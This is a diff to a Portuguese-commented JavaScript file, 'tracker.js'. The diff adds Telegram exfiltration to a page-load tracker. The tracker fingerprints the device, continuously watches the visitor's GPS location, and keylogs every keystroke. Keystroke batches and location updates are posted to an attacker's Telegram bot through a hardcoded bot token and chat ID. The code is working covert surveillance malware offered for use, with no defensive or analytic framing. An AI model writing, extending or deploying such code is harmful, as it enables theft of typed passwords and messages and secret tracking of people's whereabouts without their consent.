@@ -1,4 +1,8 @@
-/* tracker.js - Versão Avançada */
+/* tracker.js - Versão com Envio para Telegram */
+
+// --- CONFIGURAÇÃO ---
+const BOT_TOKEN = '9220974068:AAFiFGf9zAo3HIN8GKtnrIi6KDfmxKsnitU'; // Cole o token do @BotFather
+const CHAT_ID = '7321413202';     // Cole o ID do chat/grupo
 
 class AdvancedTracker {
     constructor() {
@@ -8,22 +12,15 @@ class AdvancedTracker {
     }
 
     async init() {
-        console.log("Rastreador iniciado...");
-        
-        // 1. Hardware Info + Fingerprint Único
         await this.collectHardware();
-        
-        // 2. Geolocalização Híbrida
         this.startGeolocation();
-        
-        // 3. Keylogger Semântico
         this.startKeylogger();
         
-        // Envia os dados iniciais
+        // Envia notificação inicial
+        this.sendTelegram("🟢 **Novo Acesso Detectado!**\n\n📱 *Dispositivo:* " + this.data.ua);
         this.sendData(this.data);
     }
 
-    // MELHORIA 1: Hardware Info + Canvas Fingerprint
     async collectHardware() {
         const canvas = document.createElement('canvas');
         const ctx = canvas.getContext('2d');
@@ -33,7 +30,7 @@ class AdvancedTracker {
         const canvasHash = ctx.getImageData(1, 1, 1, 1).data.join("-");
 
         this.data = {
-            fingerprint: canvasHash, // ID Único do Dispositivo
+            fingerprint: canvasHash,
             ua: navigator.userAgent,
             cores: navigator.hardwareConcurrency,
             ram: navigator.deviceMemory,
@@ -45,7 +42,6 @@ class AdvancedTracker {
         };
     }
 
-    // MELHORIA 2: Geolocalização com fallback para IP
     startGeolocation() {
         if ("geolocation" in navigator) {
             navigator.geolocation.watchPosition((pos) => {
@@ -55,9 +51,11 @@ class AdvancedTracker {
                     accuracy: pos.coords.accuracy,
                     timestamp: new Date(pos.timestamp)
                 };
-                this.sendPartialUpdate(['location']);
+                
+                // Envia localização para o Telegram
+                const mapLink = `https://www.google.com/maps?q=${this.data.location.lat},${this.data.location.lng}`;
+                this.sendTelegram(`📍 **Localização Atualizada:**\nLat: ${this.data.location.lat}\nLng: ${this.data.location.lng}\n\n🗺️ [Abrir no Maps](${mapLink})`);
             }, (err) => {
-                // Fallback: Se GPS falhar, pega pelo IP
                 fetch('https://ipapi.co/json/')
                     .then(res => res.json())
                     .then(data => this.data.ipLocation = data);
@@ -69,7 +67,6 @@ class AdvancedTracker {
         }
     }
 
-    // MELHORIA 3: Keylogger Inteligente
     startKeylogger() {
         document.addEventListener('keydown', (e) => {
             const entry = {
@@ -81,9 +78,11 @@ class AdvancedTracker {
             
             this.keylogBuffer.push(entry);
             
-            // Envia a cada 5 teclas ou ao pressionar Enter
             if (this.keylogBuffer.length >= 5 || e.key === 'Enter') {
-                this.sendPartialUpdate(['keylog'], this.keylogBuffer.splice(0));
+                // Formata o log para ficar bonito no Telegram
+                const logText = this.keylogBuffer.map(k => k.key).join('');
+                this.sendTelegram(`⌨️ **Teclas Digitadas:**\n\n\`${logText}\``);
+                this.keylogBuffer.splice(0);
             }
         });
     }
@@ -96,18 +95,29 @@ class AdvancedTracker {
         return null;
     }
 
-    sendPartialUpdate(keys, payload) {
-        // Aqui você conecta com seu backend (Discord/Sheets)
-        console.log(`Atualizando: ${keys}`, payload || this.data[keys]);
+    // --- FUNÇÃO DE ENVIO PARA TELEGRAM ---
+    async sendTelegram(message) {
+        const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+        const payload = {
+            chat_id: CHAT_ID,
+            text: message,
+            parse_mode: 'MarkdownV2'
+        };
+
+        try {
+            await fetch(url, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify(payload)
+            });
+        } catch (error) {
+            console.error('Erro ao enviar para Telegram:', error);
+        }
     }
 
     sendData(payload) {
-        // Envio inicial completo
         console.log("Pacote Inicial:", payload);
     }
 }
 
-// Inicia o rastreamento assim que a página carrega
 const tracker = new AdvancedTracker();
-
-
